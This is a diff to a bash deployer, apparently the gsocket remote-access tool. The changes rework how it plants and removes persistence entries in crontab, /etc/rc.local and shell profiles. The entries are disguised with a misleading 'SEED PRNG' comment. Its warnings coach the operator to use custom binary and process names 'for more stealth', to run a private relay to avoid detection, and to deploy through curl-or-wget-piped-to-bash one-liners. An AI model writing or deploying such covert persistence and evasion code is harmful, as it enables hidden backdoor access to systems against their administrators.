@@ -1323,12 +1323,16 @@ uninstall_rc()
 	[ -n "$GS_DRYRUN" ] && return
 	[[ ! -f "$fn" ]] && return # File does not exist
 
-	grep -F -- "${hname}" "$fn" &>/dev/null || return # not installed
+	grep -q -F -e "null #${hname}" \
+		-e "# DO NOT REMOVE THIS LINE. SEED PRNG. # ${hname}" \
+		"$fn" &>/dev/null || return # not installed
 
 	mk_file "$fn" || return
 
 	echo "Removing ${fn}..."
-	D="$(grep -v -F -- "${hname}" "$fn")"
+	D="$(grep -v -F -e "null #${hname}" \
+		-e "# DO NOT REMOVE THIS LINE. SEED PRNG. # ${hname}" \
+		"$fn")"
 	echo "$D" >"${fn}" || return
 
 	[[ ! -s "${fn}" ]] && rm -f "${fn:?}" 2>/dev/null # delete zero size file
@@ -1429,19 +1433,18 @@ uninstall()
 	uninstall_rmdir "/tmp/.gsusr-${UID}"
 
 	# Remove crontab
-	unset regex
-	regex="dummy-not-exist"
+	local patterns=()
 	for str in "${BIN_HIDDEN_NAME_RM[@]}"; do
-		# Escape regular exp special characters
-		regex+="|$(echo "$str" | sed 's/[^a-zA-Z0-9]/\\&/g')"
+		patterns+=(-e "null #${str}")
+		patterns+=(-e "# DO NOT REMOVE THIS LINE. SEED PRNG. # ${str}")
 	done
 	if [[ $OSNAME != "osx" ]] && command -v crontab >/dev/null; then
 		ct="$(crontab -l 2>/dev/null)"
-		[[ "$ct" =~ ($regex) ]] && {
+		if printf '%s\n' "$ct" | grep -q -F "${patterns[@]}"; then
 			[[ $UID -eq 0 ]] && mk_file "${CRONTAB_DIR}/root"
 			echo "Removing from crontab..."
-			echo "$ct" | grep -v -E -- "($regex)" | crontab - 2>/dev/null
-		}
+			printf '%s\n' "$ct" | grep -v -F "${patterns[@]}" | crontab - 2>/dev/null
+		fi
 	fi
 
 	i=0
@@ -1867,7 +1870,7 @@ install_system_rclocal()
 	[[ ! -x "${RCLOCAL_FILE}" ]] && return
 	echo -en "Installing access /etc/rc.local......................................."
 
-	if grep -F -- "$BIN_HIDDEN_NAME" "${RCLOCAL_FILE}" &>/dev/null; then
+	if grep -q -F -- "null #${BIN_HIDDEN_NAME}" "${RCLOCAL_FILE}" 2>/dev/null; then
 		((IS_INSTALLED+=1))
 		SKIP_OUT "Already installed in ${RCLOCAL_FILE}."
 		return	
@@ -1901,7 +1904,7 @@ install_user_crontab()
 	command -v crontab >/dev/null || return # no crontab
 	echo -en "Installing access via crontab........................................."
 	[ -z "$CRONTAB_LINE" ] && { SKIP_OUT; return ; }
-	if crontab -l 2>/dev/null | grep -F -- "$BIN_HIDDEN_NAME" &>/dev/null; then
+	if crontab -l 2>/dev/null | grep -q -F -- "null #${BIN_HIDDEN_NAME}"; then
 		((IS_INSTALLED+=1))
 		SKIP_OUT "Already installed in crontab."
 		return
@@ -1915,7 +1918,7 @@ install_user_crontab()
 	old="$(crontab -l 2>/dev/null)" || crontab - </dev/null &>/dev/null
 
 	[ -n "$old" ] && old+=$'\n'
-	[ -n "${NOTE_DONOTREMOVER}" ] && old+="${NOTE_DONOTREMOVE}"$'\n'
+	[ -n "${NOTE_DONOTREMOVE}" ] && old+="${NOTE_DONOTREMOVE}"$'\n'
 
 	#              .---------------- minute (0 - 59)
 	#              |  .------------- hour (0 - 23)
@@ -1941,7 +1944,7 @@ install_user_profile()
 	rc_file="${GS_PREFIX}${HOME}/${rc_filename}"
 
 	echo -en "Installing access via ~/${rc_filename_status:0:15}..............................."
-	if [[ -f "${rc_file}" ]] && grep -F -- "$BIN_HIDDEN_NAME" "$rc_file" &>/dev/null; then
+	if [[ -f "${rc_file}" ]] && grep -q -F -- "null #${BIN_HIDDEN_NAME}" "$rc_file" 2>/dev/null; then
 		((IS_INSTALLED+=1))
 		SKIP_OUT "Already installed in ${rc_file}"
 		return
@@ -2499,9 +2502,13 @@ gs_start
 }
 
 # Default values are known and easily detected by users/admins.
-{ [ -z "$GS_BIN" ] || [ -z "$GS_NAME" ]; } && WARN "Using default names is easily detectable. Set these for more stealth
+{ [ -z "$GS_BIN" ] || [ -z "$GS_NAME" ]; } && WARN "🙈 Using default names is easily detectable. Set these for more stealth
     ${CB}GS_BIN='<filename>'${CN}
     ${CDC}GS_NAME='<processname>'${CN}"
+[ -z "$GS_HOST" ] && WARN "😱 Using public relays is detectable.
+    Run your own relay: ${CB}${CUL}https://github.com/hackerschoice/gsocket-relay/blob/main/README2.md${CN}
+    Set ${CB}GS_HOST='<hostname>'${CN}"
+
 [[ "$GS_URL_DEPLOY" == "https://gsocket.io"* ]] && {
 	unset str
 	url="https://github.com/hackerschoice/binary/raw/refs/heads/main/gsocket"
@@ -2510,7 +2517,7 @@ gs_start
 	# [ -n "$GS_PORT" ] && str+="GS_PORT=$GS_PORT "
 	# [ -n "$GS_BEACON" ] && str+="GS_BEACON=$GS_BEACON "
 	# [ -n "$X" ] && str+="X=$X "
-	WARN "Using ${CB}${CUL}https://gsocket.io/y${CN} is noticeable. Better use
+	WARN "💩 Using ${CB}${CUL}https://gsocket.io/y${CN} is noticeable. Better use
     ${CM}${str}bash -c \"\$(curl -fsSL ${url}/${SCRIPT_DEPLOY_NAME})\"${CN}
     ${CM}${str}bash -c \"\$(wget -qO-  ${url}/${SCRIPT_DEPLOY_NAME})\"${CN}"
 }
